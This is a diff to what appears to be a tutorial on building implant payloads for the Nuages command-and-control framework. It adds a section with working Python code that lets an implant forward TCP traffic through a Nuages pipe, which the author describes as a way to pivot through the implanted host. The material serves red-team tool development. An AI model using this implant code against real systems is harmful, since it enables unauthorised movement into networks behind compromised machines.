@@ -387,7 +387,7 @@ These final three payloads are using bidirectional Nuages Pipes.
 
 ### Interactive
 I personally love this payload even though I rarely use it. I think it's really cool to get an interactive shell on an implant, especially when the traffic is tunneled through a more advanced handler such as Slack or DNS.
-We will need to create a process and interact with it, while syncing it's input/output/error streams with a Nuages pipe.
+We will need to create a process and sync it's input/output/error streams with a Nuages pipe.
 
 We will need two new pipe methods:
  - **pipe_read**: Reads any data available in a pipe
@@ -490,5 +490,62 @@ def do_interactive(self, job):
 ```
 I think the result is pretty cool:
 ![Interactive](https://user-images.githubusercontent.com/19682240/80870359-f18e8b80-8c73-11ea-9758-9f227ca6f3e2.png)
+
+### TCP Forwarding
+The logic behind TCP forwarding is similar to the interactive payload. We will open a client TCP stream and sync it with a Nuages pipe bidirectionally. We can reuse the pipe_read and pipe_readwrite methods.
+
+```Python
+def do_tcp_fwd(self, job):
+    host = job["payload"]["options"]["host"]
+    port = int(job["payload"]["options"]["port"])
+    pipe_id = job["payload"]["options"]["pipe_id"]
+    refreshrate = float(self.config["refreshrate"]) / 1000
+    buffersize = int(self.config["buffersize"])
+    # We open a client TCP socket
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.connect((host, port))
+    # We set a very short timeout on the socket to prevent hanging as
+    # we dont know the amount of data we are reading from the socket
+    s.settimeout(refreshrate)
+    try:
+        while True:
+            outbuff = ""
+            try:
+                # We try to read from the socket
+                outbuff = s.recv(buffersize)
+            # This timeout is normal
+            except socket.timeout:
+                if(len(outbuff) == 0):
+                    # If the buffer is empty, we just need to read from the pipe
+                    inbuff = self.pipe_read(pipe_id)
+                else:
+                    # If not, we send it to the pipe and receive data from the client       
+                    inbuff = self.pipe_readwrite(pipe_id, outbuff)
+                    time.sleep(refreshrate)
+                # We write what we received from the pipe to the socket
+                s.sendall(inbuff)
+                pass
+            else:
+                # If the socket did not timeout but returned "", it has been closed
+                if(len(outbuff) == 0):
+                    self.jobResult(job["_id"], "Server closed connection", False)
+                    return
+                # If we read an entire buffer before timeout (seems very unlikely)
+                else:       
+                    inbuff = self.pipe_readwrite(pipe_id, outbuff)
+                    time.sleep(refreshrate)
+                    s.sendall(inbuff)
+    except Exception as e:
+            # If the pipe has been deleted
+        if(str(e) == "404"):
+            self.jobResult(job["_id"], "Client closed connection", False)
+            return
+        else:
+            raise(e)
+```
+That was a lot simpler than expected! We can now use our implant to pivot:
+![TCP](https://user-images.githubusercontent.com/19682240/80870680-12f07700-8c76-11ea-9700-f7ed969aae16.png)
+
+
 
 
